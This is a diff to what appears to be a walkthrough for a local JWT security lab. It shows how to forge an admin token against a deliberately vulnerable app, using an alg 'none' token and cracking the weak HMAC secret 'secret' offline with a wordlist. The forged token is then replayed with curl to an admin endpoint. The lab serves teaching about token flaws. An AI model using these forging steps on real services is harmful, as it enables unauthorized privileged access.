@@ -42,6 +42,8 @@ payload = base64url({"username":"student","role":"admin"})
 token   = header + "." + payload + "."
 ```
 
+Or generate it with `python3 forge_vulnerable.py none`.
+
 Open `http://localhost:8081`, log in as `student` / `demo`, then run in the
 browser console:
 
@@ -72,26 +74,21 @@ attacker tries candidate secrets from a wordlist, recomputing the HMAC for the
 captured token and comparing it with the token signature. A candidate match
 reveals the secret; here the weak secret `secret` is found.
 
-**Step 3 — Forge the admin token with the recovered secret:**
+**Step 3 — Crack the secret and forge the admin token:**
 
 ```fish
-python3 forge_vulnerable.py $TOKEN
+set FORGED (python3 forge_vulnerable.py $TOKEN)
+# prints to terminal: recovered secret: secret
 ```
 
-Example output:
-
-```text
-recovered secret: secret
-forged admin token: eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6InN0dWRlbnQiLCJyb2xlIjoiYWRtaW4iLCJleHAiOjF9.nDhjbNCt0CHpxnyfyzuGzxnPKbhXKq9AI7ZB0bb2xFc
-```
-
-The forged payload is `{"username":"student","role":"admin","exp":1}`.
-It is expired, but vulnerable mode ignores `exp`.
+The script tries candidate secrets offline, recovers `secret`, and outputs the
+forged admin token into `FORGED`. The payload is
+`{"username":"student","role":"admin","exp":1}`; it is expired, but vulnerable
+mode ignores `exp`.
 
 **Step 4 — Replay the forged admin token:**
 
 ```fish
-set FORGED (python3 forge_vulnerable.py $TOKEN | sed -n 's/^forged admin token: //p')
 curl -s localhost:8081/api/admin -H "Authorization: Bearer $FORGED"
 # {"message":"admin panel","username":"student"}  -> 200
 ```
